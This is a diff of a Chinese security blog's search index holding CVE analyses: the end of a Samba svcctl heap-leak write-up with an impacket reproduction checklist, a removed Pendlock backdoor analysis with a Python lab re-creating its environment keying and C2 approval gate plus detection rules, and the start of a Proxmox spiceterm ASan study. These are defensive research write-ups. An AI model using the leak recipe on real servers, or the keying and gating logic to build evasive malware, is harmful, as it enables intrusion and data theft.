+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">rpcd_classic[739535]: INTERNAL ERROR: Signal 11: Segmentation fault in rpcd_classic pid 739535 (4.22.11-Debian-4.22.11+dfsg-0+deb13u1)</span><br><span class="line">BACKTRACE: 24 stack frames</span><br><span class="line">  #4 libndr.so.6(ndr_print_array_uint8+0xb2)</span><br><span class="line">  #5 libndr-standard.so.0(ndr_print_svcctl_QueryServiceStatusEx+0x12d)</span><br><span class="line">  #6 libndr.so.6(ndr_print_function_debug+0x68)</span><br><span class="line">  #7 rpcd_classic(svcctl__op_reply+0x2e10)</span><br></pre></td></tr></table></figure>
+<p>原因是服务端 stub 在序列化回包前，会按 debug 级别用  <code>ndr_print_*</code>  把整个 out 结构打一遍；它照  <code>needed</code> （8192）去走那个 36 字节的 blob，走到底踩进没映射的页。我回头用 log level 0/1/2/3 各打了 5 发 8192 的泄露，都没崩 —— 所以这是 &quot;开了高 debug 的机器&quot; 才有的额外暴击，而且一次 SIGSEGV 会把同一个 worker 上所有客户端的连接一起带走。对外服务的 samba 别长期挂着 log level 10 排障就对了。</p>
+<h2 id="怎么修-怎么查"><a class="anchor" href="#怎么修-怎么查">#</a> 怎么修、怎么查</h2>
+<p>修复版本：Samba 4.25.4 / 4.24.11 / 4.23.15，Debian 已经回移到 4.22.11+dfsg-0+deb13u3（我们实测该版本全矩阵 0 泄露）。补丁做的事情： <code>buffer_size = blob.length</code> ，补  <code>blob.length &gt; r-&gt;in.offered</code>  的边界检查，再把 blob  <code>memcpy</code>  进 stub 分配好的 8192 字节缓冲里，顺带把  <code>svc_stat_proc = &#123;&#125;</code>  的初始化也补了。</p>
+<div class="note warning">
+<p><strong>缓解与自查</strong></p>
+<ul>
+<li>不能立刻升级的话， <code>restrict anonymous = 2</code>  能断掉匿名这条路（匿名打印 / 匿名共享会一起受影响），advisory 也是这么建议的。</li>
+<li>自查别只发 offered=36 的请求，那玩意儿在漏洞版上也返回全零；至少看到 offered=40 出现非零才算数。比较稳的办法是打 8192 看尾部非零字节。</li>
+<li>默认 log level 下这几条匿名 svcctl 请求不留什么痕迹（我们 log level 0~3 全程无感），要审计得自己上 full_audit 或者抓 IPC$ 的匿名会话。</li>
+</ul>
+</div>
+<div class="note info">
+<p><strong>复现清单</strong></p>
+<ol>
+<li>一台 Debian 13 VM，装 samba 4.22.11+dfsg-0+deb13u1（先关掉系统 smbd/nmbd/winbind）。</li>
+<li><code>ip netns add sambalab</code>  把 smbd 关进 netns，只留  <code>interfaces = lo</code>  +  <code>bind interfaces only = yes</code> ，别碰真网卡。</li>
+<li>smb.conf 里  <code>security = user</code> 、 <code>map to guest = bad user</code> 、 <code>restrict anonymous = 0</code> 、 <code>load printers = no</code> 。</li>
+<li>起 smbd 前记得  <code>cd /tmp &amp;&amp; TMPDIR=/tmp</code> （见下面踩坑第一条）。</li>
+<li>impacket venv 里：匿名连  <code>\pipe\svcctl</code>  →  <code>hROpenSCManagerW(dwDesiredAccess=SC_MANAGER_CONNECT)</code>  →  <code>hROpenServiceW(&quot;Spooler&quot;, SERVICE_QUERY_STATUS)</code>  →  <code>RQueryServiceStatusEx(info_level=0, cbBufSize=8192)</code> ，然后直接拆 4 字节 NDR 长度 + 缓冲。</li>
+</ol>
+</div>
+<h2 id="踩过的三个坑"><a class="anchor" href="#踩过的三个坑">#</a> 踩过的三个坑</h2>
+<p><strong>坑一：匿名开 IPC$ 一直是 STATUS_ACCESS_DENIED。</strong> 日志里  <code>Successful AuthZ: [SMB2,NTLMSSP] user [NT AUTHORITY]\[ANONYMOUS LOGON] [S-1-5-7]</code>  之后照样被拒（0xc0000022）。翻了 samba 的  <code>loadparm.c</code>  才知道  <code>lp_add_ipc()</code>  把 IPC$ 这个 share 的 path 设成了  <code>tmpdir()</code> ；而我 shell 里的 TMPDIR 指向一个 nobody (65534) 进不去的目录， <code>vfs_ChDir</code>  失败就把整个连接拒了。启动 smbd 前  <code>cd /tmp &amp;&amp; TMPDIR=/tmp</code> ，问题消失。</p>
+<p><strong>坑二： <code>/usr/libexec/samba/samba-dcerpcd</code>  和 smbd 里编译死的  <code>/usr/lib/x86_64-linux-gnu/samba</code>  对不上。</strong> dcerpcd 起不来的时候，所有管道访问还是 access denied，看着像权限问题，其实是找不到 helper。我手工做了几个软链接才把 dcerpcd 和 5 个 rpcd_classic 拉起来。</p>
+<p><strong>坑三：impacket 的  <code>dce.bind()</code>  在口令错误时不抛异常。</strong> 它发完最后一轮 NTLM 报文就 return，服务端的 bind_nak 根本没读，屏幕上会打印 &quot;BIND SUCCEEDED (unexpected!)&quot;—— 其实认证早就失败了，别被它骗。</p>
+<p>参考：Samba 安全公告 CVE-2026-125632、Samba bug #16247、Debian 安全跟踪页（samba 4.22.11+dfsg-0+deb13u3 changelog）、公开 PoC 仓库 Dannners/CVE-2026-125632_POC。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>Samba</tag>
+        <tag>CVE-2026-125632</tag>
+        <tag>堆越界读</tag>
+        <tag>DCE/RPC</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>CVE-2026-125632 补完：NTOWF 定向回捞、worker 编号指纹与 300 次 8 KiB 采样</title>
     <url>/2026/12/22/samba-svcctl-cve-2026-125632-ntowf-priming/</url>
     <content><![CDATA[<h2 id="cve-2026-125632-补完ntowf-定向回捞-worker-编号指纹与-300-次-8-kib-采样"><a class="anchor" href="#cve-2026-125632-补完ntowf-定向回捞-worker-编号指纹与-300-次-8-kib-采样">#</a> CVE-2026-125632 补完：NTOWF 定向回捞、worker 编号指纹与 300 次 8 KiB 采样</h2>
@@ -2498,8 +3179,8 @@
         <category>安全研究</category>
       </categories>
       <tags>
-        <tag>漏洞分析</tag>
         <tag>漏洞复现</tag>
+        <tag>漏洞分析</tag>
         <tag>Samba</tag>
         <tag>CVE-2026-126983</tag>
       </tags>
@@ -2629,8 +3310,8 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>漏洞分析</tag>
         <tag>Linux内核</tag>
+        <tag>漏洞分析</tag>
         <tag>CVE-2026-143204</tag>
         <tag>CVE-2026-143466</tag>
         <tag>Use-After-Rebirth</tag>
@@ -3411,525 +4092,6 @@
       </categories>
       <tags>
         <tag>线路</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>只对一台机器解锁：拆 Pendlock 的审批闸门与环境密钥</title>
-    <url>/2026/12/22/pendlock-approval-gate-env-keying/</url>
-    <content><![CDATA[<h2 id="一个被端侧拦了三次的投递链"><a class="anchor" href="#一个被端侧拦了三次的投递链">#</a> 一个被端侧拦了三次的投递链</h2>
-<p>Bitdefender 在 12 月公开了 Rust 后门 Pendlock 的分析：英国一家机构在 10 月 13 日 11:55 落地  <code>C:\Users\Public\kcinst32.dll</code> ，11:57 由服务拉起  <code>cmd.exe /c start C:\Users\Public\kcinst.exe</code> （SYSTEM 权限），12:21 换成第二版重试；9 天后 10 月 22 日 16:23 又换第三版，16:24 再次拉起。三次 loader 全被端侧拦下，植入体一次都没跑起来，但攻击者换版本的节奏没停。</p>
-<a id="more"></a>
-<p>这条链的每一段都能在公开报告里对上号：loader  <code>KcInst32.dll</code>  只有 18,944 字节，导出函数  <code>KcPostInstall</code>  是空的，活全在  <code>DllMain</code>  里；它读取同目录的  <code>unknown.ico</code> （154 KB 的 Donut shellcode，Chaskey-CTR 加密），解密出约 200 KB 的 Rust stager，映射进隐藏且挂起的  <code>msiexec.exe</code>  里执行。stager 自带静态链接的 mbedTLS 1.2，直接走 Winsock 发  <code>POST /api/v2/sdk/init</code> ，UA 写成  <code>WorkspaceCloud-SDK/4.2.1</code> ，C2 挂在 CloudFront 后面。植入体是 515 KB 的 Rust DLL，编译时间 2026-09-20 04:32 UTC，比 stager 晚 10 分钟，支持 40 条命令。</p>
-<p>入口怀疑是内网那台 AhsayCBS 备份服务器，对应 CVE-2026-105133 与 CVE-2026-105134，厂商热修发布于 10 月 12 日，正好在第一次投递前一天。报告也写明这只是时间窗口吻合，没有拿到实锤。</p>
-<p>真正让这套东西值得单独拆的，是它对付沙箱和哈希情报的方式：不靠免杀，靠「不给」。</p>
-<h2 id="四层关卡域-审批-主机名-重加密"><a class="anchor" href="#四层关卡域-审批-主机名-重加密">#</a> 四层关卡：域、审批、主机名、重加密</h2>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797969979371-z1q22-pendlock-layers.png?v=2" alt="Pendlock 四层过滤示意" /></p>
-<p><strong>第一层，loader 绑域。</strong> 第三版 loader 读取本机的 AD DNS 域名，做 SHA-256 后与内置哈希比对；不匹配就静默返回，宿主进程照常运行，不报错也不崩。匹配后用「域名 + 载荷头部盐」的 SHA-256 切出 AES-128-CBC 的 key 和 IV。域名本身不写在 loader 里，所以副本拿到别处根本解不开 —— 代价是攻击者动手前就得知道目标的内部域名。</p>
-<p><strong>第二层，C2 审批闸门。</strong> stager 把主机指纹（计算机名、AD 域、PID、宿主进程名，英国版还加了 MAC）用 AES-256-GCM 加密后塞进  <code>d</code>  字段， <code>fp</code>  其实是 build ID（AES key 的 SHA-256 前 16 位 hex）。C2 的回复只有四种： <code>pending</code> （≤256 字节，睡 14.6~25.4 秒再问，实现是  <code>14600 + rand() % 10801</code>  毫秒）、 <code>denied</code> （退出）、大于 256 字节（才是加密载荷）、其他（重试，连续三次失败后重新解析域名）。沙箱跑 stager 只能拿到 endless pending 或者 denied。</p>
-<p><strong>第三层，植入体绑单机。</strong> 配置块是 1024 字节，AES-128-ECB 加密，key 拆成  <code>CONFIG_KEY_PART_0</code> ~ <code>3</code>  四个 dword 放在  <code>.text</code>  段里，解密后开头是  <code>DE C0 AD DE BE EF CA FE</code> 。偏移  <code>0x23C</code>  是 keying 模式（0 关闭、1 计算机名、2 首块网卡 MAC 小写 12 位 hex、3 DNS 域）， <code>0x240</code>  存 32 字节 SHA-256 期望值。不匹配就  <code>ExitProcess(0)</code> ，在任何规避代码和网络代码之前。v2.5.3 相比 v2.5.2，1,243 个函数里 1,240 个完全一样，只多了两个新函数和改了一处启动调用 —— 加这把锁的成本极低。</p>
-<p><strong>第四层，每次下载重加密。</strong> Bitdefender 隔半小时从活 C2 取了两次载荷，两份文件除了加密配置块和解它的 key 之外完全一致。C2 每次现生成随机 key 重封装配置，所以同主机两次下载的哈希必然不同，哈希共享情报直接失效。</p>
-<div class="note warning">
-<p>第四层不是锁。key 跟着文件一起发，谁拿到文件都能解开配置 —— 它挡的是「同一个哈希传给下一个受害者」，不是「拿到副本的人运行它」。真正让副本失效的是第一层和第三层。</p>
-</div>
-<h2 id="本地复刻把四层压进一个脚本"><a class="anchor" href="#本地复刻把四层压进一个脚本">#</a> 本地复刻：把四层压进一个脚本</h2>
-<p>公开报告把协议和字段都给全了，我照着在 Linux 上写了个 160 行的实验脚本，不联网、不碰任何真实样本，只验证每一层的判定逻辑和量化表现。核心就是三段： <code>loader_build/loader_open</code>  做域锁， <code>seal_config/implant_run</code>  做主机名锁， <code>C2.poll</code>  做闸门和重加密。</p>
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">loader_open</span>(<span class="params">blob: bytes, domain: str</span>) -&gt; bytes | <span class="keyword">None</span>:</span></span><br><span class="line">    salt, want, ct = blob[:<span class="number">16</span>], blob[<span class="number">16</span>:<span class="number">48</span>], blob[<span class="number">48</span>:]</span><br><span class="line">    <span class="keyword">if</span> sha256(domain.encode()) != want:      <span class="comment"># 不匹配就安静返回</span></span><br><span class="line">        <span class="keyword">return</span> <span class="literal">None</span></span><br><span class="line">    kh = sha256(domain.encode() + salt)</span><br><span class="line">    dec = Cipher(algorithms.AES(kh[:<span class="number">16</span>]), modes.CBC(kh[<span class="number">16</span>:<span class="number">32</span>])).decryptor()</span><br><span class="line">    pt = dec.update(ct) + dec.finalize()</span><br><span class="line">    <span class="keyword">return</span> pt[:-pt[<span class="number">-1</span>]]</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">implant_run</span>(<span class="params">pkg: dict</span>) -&gt; int:</span></span><br><span class="line">    key = bytes.fromhex(pkg[<span class="string">&quot;key&quot;</span>])</span><br><span class="line">    dec = Cipher(algorithms.AES(key), modes.ECB()).decryptor()</span><br><span class="line">    raw = dec.update(bytes.fromhex(pkg[<span class="string">&quot;cfg_ct&quot;</span>])) + dec.finalize()</span><br><span class="line">    cfg = json.loads(raw.rstrip(<span class="string">b&quot;\x00&quot;</span>))</span><br><span class="line">    mode = cfg[<span class="string">&quot;keying_mode&quot;</span>]                     <span class="comment"># 1=主机名 2=MAC 3=域</span></span><br><span class="line">    got = sha256(host_value(mode)).hex()</span><br><span class="line">    <span class="keyword">if</span> <span class="keyword">not</span> hmac.compare_digest(got, cfg[<span class="string">&quot;sealed&quot;</span>]):</span><br><span class="line">        <span class="keyword">return</span> <span class="number">3</span>                                  <span class="comment"># 对应 ExitProcess(0) 之前退出</span></span><br><span class="line">    <span class="keyword">return</span> <span class="number">0</span></span><br></pre></td></tr></table></figure>
-<p>闸门部分照着报告里的时序写： <code>pending</code>  时真的睡  <code>14.6 + rand(0,10.8)</code>  秒， <code>denied</code>  直接返回，批准后每次生成新的 32 字节 AES-GCM key 重封装。</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py lock1</span><br><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py lock2</span><br><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py gate</span><br></pre></td></tr></table></figure>
-<p>跑出来的结果（本机实测，原样粘贴）：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[lock1] blob=640B  sha256=9b64e5081888119c</span><br><span class="line">[lock1] open in  corp.example.internal: OK</span><br><span class="line">[lock1] open in  lab.local: None (静默退出)</span><br><span class="line">[lock2] host=WS-0421 本机跑 -&gt; exit=0</span><br><span class="line">[lock2] 复制到 OTHER-PC -&gt; exit=3</span><br><span class="line">[lock2] mode2(MAC) exit=0  mode3(domain) exit=0</span><br><span class="line">[lock2] mode3 换域 wrong.local -&gt; exit=3</span><br><span class="line">[gate] sandbox init -&gt; &#123;&quot;status&quot;: &quot;pending&quot;&#125;</span><br><span class="line">[gate] sandbox poll #1 -&gt; b&#x27;&#123;&quot;status&quot;: &quot;pending&quot;&#125;&#x27; (23.5s)</span><br><span class="line">[gate] sandbox poll #2 -&gt; b&#x27;&#123;&quot;status&quot;: &quot;pending&quot;&#125;&#x27; (38.4s)</span><br><span class="line">[gate] approved payload1=2179B sha256=ccdbc5f9efa1a64a</span><br><span class="line">[gate] approved payload2=2179B sha256=d4ea203d278e9907</span><br><span class="line">[gate] same-hash? False</span><br><span class="line">[gate] payload1/payload2 内层配置相同? True  外层 key 不同? True</span><br><span class="line">[gate] payload1 本机跑 exit=0  payload2 本机跑 exit=0</span><br><span class="line">[gate] payload1 拷到 OTHER-PC exit=3</span><br></pre></td></tr></table></figure>
-<p>几个数字值得记一下：沙箱两次轮询实际耗了 23.5 秒和 38.4 秒（每轮随机 14.6~25.4 秒，加上脚本开销）；同主机两次下载哈希分别是  <code>ccdbc5f9…</code>  和  <code>d4ea203d…</code> ，内层配置字节完全一致，只有外层 key 换了；两份在本机都返回 0，拷到  <code>OTHER-PC</code>  都返回 3。整个实验从写到跑完不到 10 分钟，说明这套「闸门 + 环境密钥」的工程门槛并不高，麻烦的是前期情报（目标内部域名）和投递。</p>
-<h2 id="踩到的坑"><a class="anchor" href="#踩到的坑">#</a> 踩到的坑</h2>
-<ol>
-<li><strong>哈希大小写。</strong> Windows 的  <code>GetComputerNameW</code>  返回的计算机名通常是大写，我的脚本一开始拿  <code>socket.gethostname()</code>  的小写值去比对，同一台机器直接 exit=3。做样本分析时如果复算 keying 哈希对不上，先怀疑大小写和编码，再怀疑 keying 模式。</li>
-<li><strong>判载荷看长度，不看内容。</strong> 报告写得很清楚：HTTP 200 且响应 ≤256 字节，才去看里面是不是  <code>pending</code> / <code>denied</code> ；超过 256 字节直接当载荷。反过来写解析器，把 JSON 解析成功当判据，遇到畸形载荷会走错分支。</li>
-<li><strong> <code>pending</code>  的阈值和重试。</strong>  <code>14600 + rand() % 10801</code>  毫秒意味着 15~25 秒一轮，连续三次失败后丢弃缓存的 C2 地址重新解析域名。沙箱如果只等 60 秒就下结论「无外联」，会漏掉后面几轮。</li>
-<li><strong>第四层不是锁。</strong> 我在实验里专门打了  <code>内层配置相同? True</code>  这一行：同主机两份载荷都能跑，说明重加密只改变文件哈希。看到「每次哈希不同」就以为副本无法运行，是误读。</li>
-<li><strong>反射加载后的头部擦除。</strong> stager 映射 DLL 后会抹掉 PE 头，内存扫描按 MZ/PE 特征找模块会漏；报告里的猎杀建议是盯行为，不是盯内存镜像。</li>
-</ol>
-<h2 id="别追哈希追行为"><a class="anchor" href="#别追哈希追行为">#</a> 别追哈希，追行为</h2>
-<p>报告末尾那句判断很实在：攻击者能把每个副本都改掉，改不掉的是「必须先创建宿主进程、必须先连 C2」。我按这个思路写了个小脚本  <code>hunt_pendlock.py</code> ，把六条行为规则挂到 JSONL 事件流上，用 10 条合成事件（4 条正常、6 条恶意）跑了一遍：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[S1] 2026-10-13T11:57:02Z host=srv-bak01 服务安装指向 Users\Public 下的 cmd 启动</span><br><span class="line">[S6] 2026-10-13T11:57:02Z host=srv-bak01 服务安装 10 秒内即被删除且指向 Public 目录批处理</span><br><span class="line">[S2] 2026-10-13T11:57:04Z host=srv-bak01 msiexec 以挂起且无 /i /x 参数启动（sacrificial process）</span><br><span class="line">[S4] 2026-10-13T11:57:05Z host=srv-bak01 服务器直接向 1.1.1.1 / 8.8.8.8 发 53 端口 DNS</span><br><span class="line">[S5] 2026-10-13T11:57:06Z host=srv-bak01 SDK 伪装 UA 打 /api/v2/sdk/init</span><br><span class="line">[S3] 2026-10-13T12:20:44Z host=srv-ita02 wsmprovhost 不带 -Embedding 启动</span><br><span class="line">[S6] 2026-10-13T12:21:10Z host=srv-bak01 服务安装 10 秒内即被删除且指向 Public 目录批处理</span><br><span class="line"></span><br><span class="line">scanned=10 hits=7</span><br></pre></td></tr></table></figure>
-<p>4 条正常事件（ <code>svchost.exe -k netsvcs</code>  服务、 <code>explorer.exe</code>  启动、内网 DNS、普通浏览器 UA）零命中，6 条恶意事件命中 7 次（S1 和 S6 同时命中同一条服务安装）。规则不依赖文件哈希、域名或 UA 的完整值，换 build、换 CloudFront 域名都还在。</p>
-<div class="note info">
-<p>六条规则对应的事件源：Sysmon EID 1（进程创建，看  <code>suspended</code> 、命令行里有没有  <code>/i</code> 、 <code>-Embedding</code> ）、EID 13 注册表（服务项）、Windows System 日志 7045（服务安装，配合「10 秒内删除」的时间窗）、Sysmon EID 22（DNS 查询，看目标服务器是不是直连 1.1.1.1/8.8.8.8）、TLS 代理日志（ <code>WorkspaceCloud-SDK/4.2.1</code> 、 <code>/api/v2/sdk/init</code> ）。</p>
-</div>
-<h2 id="防守侧优先级"><a class="anchor" href="#防守侧优先级">#</a> 防守侧优先级</h2>
-<p>报告给的几条建议按投入产出排一遍：</p>
-<ol>
-<li><strong>拦「牺牲进程」行为，不拦文件。</strong> 新创建的系统进程处于挂起态、缺少常规参数（ <code>msiexec</code>  没有  <code>/i</code>  或  <code>/x</code> 、 <code>wsmprovhost</code>  没有  <code>-Embedding</code> ），随后发起外联 —— 英国版是  <code>msiexec.exe</code> ，意大利版是  <code>wsmprovhost.exe</code> 。误报点在于正常安装也会用  <code>msiexec</code> ，先把软件分发工具的行为基线跑出来。</li>
-<li><strong>短命服务 + Public 目录批处理。</strong>  <code>gethostsystem</code>  这类提权会在几秒内创建服务、执行  <code>C:\Users\Public</code>  下的  <code>.bat</code> 、再删掉服务。7045 事件里看到  <code>ImagePath</code>  指向  <code>cmd.exe</code>  加 Public 目录批处理，直接告警。</li>
-<li><strong>服务器出站 DNS 收口。</strong> stager 自己解析域名，顺序是缓存 → 直连 1.1.1.1/8.8.8.8 的 UDP 53 → DoH → 系统解析器。把服务器出站 DNS 强制走内网解析器，能把这条路径逼到可记录的日志里。</li>
-<li><strong>留内存和全流量。</strong> 所有样本共用一个静态 PSK（Bitdefender 没公开值），内层 AES-GCM 的 key 由 HKDF-SHA256 从 PSK 派生，salt 是  <code>c2-framework-psk-salt-v1</code> 、info 是  <code>c2-encryption-key</code> 。外层 TLS 能解开的话，内层理论上可以离线解 —— 这属于事后取证手段，不是控制措施。</li>
-<li><strong>备份服务器按域控的待遇打补丁和监控。</strong> 英国那条链的命令就是从备份服务器发出来的。这类机器挂着全网凭据，管理口应收进管理员网段。</li>
-<li><strong>IOC 当参考，不当判据。</strong> 公开 IOC 在 Bitdefender 的  <code>malware-ioc</code>  仓库  <code>2026_12-pendlock-iocs.csv</code> ，包含哈希和 build ID；但既然每个副本哈希都不同，IOC 主要用来回溯日志，不是拦截依据。</li>
-</ol>
-<div class="note success">
-<p>可量化的结论：loader 18,944 字节、unknown.ico 154 KB、stager 约 200 KB、implant 515 KB / 40 条命令、3 个 loader 版本 / 9 天、pending 间隔 14.6~25.4 秒、载荷阈值 256 字节、配置块 1,024 字节、keying 模式 4 种、HKDF 输出 32 字节 AES-256-GCM key。行为规则 6 条，10 条合成事件命中 7 次、4 条正常事件零误报。</p>
-</div>
-]]></content>
-      <categories>
-        <category>安全研究</category>
-      </categories>
-      <tags>
-        <tag>恶意代码分析</tag>
-        <tag>Pendlock</tag>
-        <tag>免杀对抗</tag>
-        <tag>环境密钥</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>把 34 GiB 的界面塞进 2 MiB：Proxmox spiceterm/vncterm 五连洞补丁逆推与 ASan 实测（CVE-2026-157312 系列）</title>
-    <url>/2026/12/22/proxmox-console-spiceterm-int-wrap-cve-2026-157312-asan/</url>
-    <content><![CDATA[<h2 id="从一个-2-mib-的-calloc-说起"><a class="anchor" href="#从一个-2-mib-的-calloc-说起">#</a> 从一个 2 MiB 的 calloc 说起</h2>
-<p>12 月 22 日 Proxmox 发布 PSA-2026-00144-1，spiceterm 3.4.3、vncterm 1.9.3 一次修掉 5 个 CVE：CVE-2026-157310（vncterm CSI 越界写）、CVE-2026-157311（spiceterm CSI 越界写）、CVE-2026-157312（spiceterm 整型溢出，9.9）、CVE-2026-157313（spiceterm 剪贴板堆越界读）、CVE-2026-157866（vncterm 内嵌 LibVNCServer 的 Tight 编码器堆溢出）。发现者 John JEAN（Wargan），修复 Fabian Grünbichler。</p>
-<a id="more"></a>
-<p>这两个程序是 PVE 里点「Console」时被拉起来的终端模拟器，跑在宿主机上、<strong>以 root 身份</strong>，每个控制台会话一个进程。所谓 guest→host 隔离，在它们这一层就是一条 pty：容器里  <code>cat</code>  出来的字节、虚拟机串口吐出来的字节，都会原样喂进宿主机 root 进程的转义序列解析器。SPICE 那条路更直接，客户端发来的 agent 消息（剪贴板、显示器尺寸）也落在同一个进程里。</p>
-<p>:::note info 一句话版<br />
-五个 CVE 里最容易复现的两条都出自同一个  <code>int</code> ： <code>spiceterm_resize()</code>  的  <code>width * total_height</code>  截成 32 位之后只剩 1/16384， <code>ESC[nP/@/S</code>  的参数则能把偏移打到 cells 前后 ±2 GiB。3.4.3 把 9 个补丁一次打完，但新加的  <code>msg_pending</code>  状态机有一个 4 GiB 的坑，粘大段文本也被顺手限制到了 2028 字节。<br />
-:::</p>
-<p>这次补丁系列一共 9 个提交，改动量不大，但味道很密：一个 32 位乘法、一个无上限的 CSI 参数、一个 off-by-one、一个「先乘后检查」。我把 3.4.2 和 3.4.3 两棵树都拉下来，用 spiceterm 自己的  <code>spiceterm.c</code>  编了个不接 SPICE 的 harness，ASan + UBSan 实测了每一条。下面把补丁、复现、以及两个公开分析里没写的副作用一起摆出来。</p>
-<table>
-<thead>
-<tr>
-<th>提交 (spiceterm)</th>
-<th>一句话</th>
-<th>对应</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td><code>4b24206</code></td>
-<td>CSI 参数计数 ≤16、数值饱和到 0xffff</td>
-<td>CVE-2026-157311</td>
-</tr>
-<tr>
-<td><code>aaf958b</code></td>
-<td>ICH ( <code>ESC[n@</code> ) off-by-one 写 8 字节</td>
-<td>同系列</td>
-</tr>
-<tr>
-<td><code>cd1c5ca</code></td>
-<td>滚动范围检查  <code>top + lines</code>  溢出</td>
-<td>同系列</td>
-</tr>
-<tr>
-<td><code>1a4035c</code></td>
-<td>resize 尺寸 clamp 到 2560×1440</td>
-<td>CVE-2026-157312</td>
-</tr>
-<tr>
-<td><code>cc5bd41</code></td>
-<td>pty 读取失败后不再拿  <code>len=-1</code>  去解析</td>
-<td>pty 健壮性</td>
-</tr>
-<tr>
-<td><code>049834f</code></td>
-<td>vdagent 分块 / 消息长度校验</td>
-<td>CVE-2026-157313</td>
-</tr>
-<tr>
-<td><code>1f060f5</code>  /  <code>86efbea</code>  /  <code>c255b47</code></td>
-<td>剪贴板、光标、环形缓冲区的内存错误</td>
-<td>同系列</td>
-</tr>
-</tbody>
-</table>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797979979891-16cge-fig1_attack_surface.png?v=2" alt="spiceterm 两条不可信输入路径与 7 个补丁的落点" /></p>
-<h2 id="把-342-343-编成-asan-harness"><a class="anchor" href="#把-342-343-编成-asan-harness">#</a> 把 3.4.2 / 3.4.3 编成 ASan harness</h2>
-<p>仓库本身很好编，依赖就三个。关键是别去接真正的 SPICE server： <code>spiceterm_putchar()</code> 、 <code>init_spiceterm()</code>  这些都在  <code>spiceterm.c</code>  里，只要把  <code>screen.c</code>  的几个绘制回调打成空函数，就能拿到一个纯粹的「字节进、内存错误出」的驱动程序。</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">apt-get install -y --no-install-recommends libspice-server-dev \</span><br><span class="line">    libspice-protocol-dev libglib2.0-dev pkg-config</span><br><span class="line">git <span class="built_in">clone</span> https://git.proxmox.com/git/spiceterm.git</span><br><span class="line"><span class="built_in">cd</span> spiceterm &amp;&amp; git worktree add ../spiceterm-vuln 4b24206^   <span class="comment"># 3.4.2 基线 ed0cf40</span></span><br><span class="line"><span class="built_in">cd</span> ../spiceterm-vuln/src</span><br><span class="line">gcc -fsanitize=address,undefined -fno-omit-frame-pointer -g -O1 \</span><br><span class="line">    $(pkg-config --cflags glib-2.0 spice-protocol spice-server) \</span><br><span class="line">    ../../harness.c input.c event_loop.c auth-pve.c -o h_vuln \</span><br><span class="line">    -lutil $(pkg-config --libs glib-2.0 spice-protocol spice-server)</span><br></pre></td></tr></table></figure>
-<p>harness 的骨架很短，就是  <code>init_spiceterm(vt, 744, 400)</code>  之后逐字节喂  <code>spiceterm_putchar()</code> ：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="meta">#<span class="meta-keyword">define</span> main spiceterm_main</span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">include</span> <span class="meta-string">&quot;spiceterm.c&quot;</span></span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">undef</span> main</span></span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">static</span> spiceTerm *<span class="title">mkterm</span><span class="params">(<span class="keyword">uint32_t</span> w, <span class="keyword">uint32_t</span> h)</span> </span>&#123;</span><br><span class="line">    spiceTerm *vt = g_malloc0(<span class="keyword">sizeof</span>(spiceTerm));</span><br><span class="line">    SpiceScreen *scr = g_malloc0(<span class="keyword">sizeof</span>(SpiceScreen));   <span class="comment">// 假 screen，只喂尺寸</span></span><br><span class="line">    vt-&gt;screen = scr; vt-&gt;utf8 = <span class="number">1</span>;</span><br><span class="line">    init_spiceterm(vt, w, h);                            <span class="comment">// 744x400 -&gt; 93 列 x 25 行</span></span><br><span class="line">    <span class="keyword">return</span> vt;</span><br><span class="line">&#125;</span><br><span class="line"><span class="function"><span class="keyword">static</span> <span class="keyword">void</span> <span class="title">feed</span><span class="params">(spiceTerm *vt, <span class="keyword">const</span> <span class="keyword">char</span> *s, <span class="keyword">int</span> n)</span> </span>&#123;</span><br><span class="line">    <span class="keyword">for</span> (<span class="keyword">int</span> i = <span class="number">0</span>; i &lt; n; i++) spiceterm_putchar(vt, (<span class="keyword">unsigned</span> <span class="keyword">char</span>)s[i]);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>踩了个小坑：这台机器上有个环境库在  <code>ldd</code>  里排在  <code>libasan.so</code>  前面，ASan 直接拒跑（ <code>ASan runtime does not come first in initial library list</code> ），跑的时候得  <code>LD_PRELOAD=$(gcc -print-file-name=libasan.so)</code> 。默认几何 744×400 换算下来是 93 列 × 25 行， <code>total_height = height * 20 = 500</code> ， <code>cells</code>  一次  <code>calloc</code>  是  <code>93 * 500 * 8 = 372,000</code>  字节 —— 后面所有「多少字节之外」都以这个数字为参照。</p>
-<h2 id="cve-2026-15731232-位的乘法34-gb-的界面"><a class="anchor" href="#cve-2026-15731232-位的乘法34-gb-的界面">#</a> CVE-2026-157312：32 位的乘法，34 GB 的界面</h2>
-<p>补丁  <code>1a4035c</code>  的提交信息写得很直白： <code>spiceterm_resize()</code>  的 width /height 直接来自 SPICE 客户端的  <code>VD_AGENT_MONITORS_CONFIG</code> ， <code>spice_screen_resize()</code>  会把主画面夹到  <code>MAX_WIDTH x MAX_HEIGHT</code> ，但  <code>init_spiceterm()</code>  拿到的是<strong>没夹过</strong>的原值，然后用 int 乘法算 cell 数量：</p>
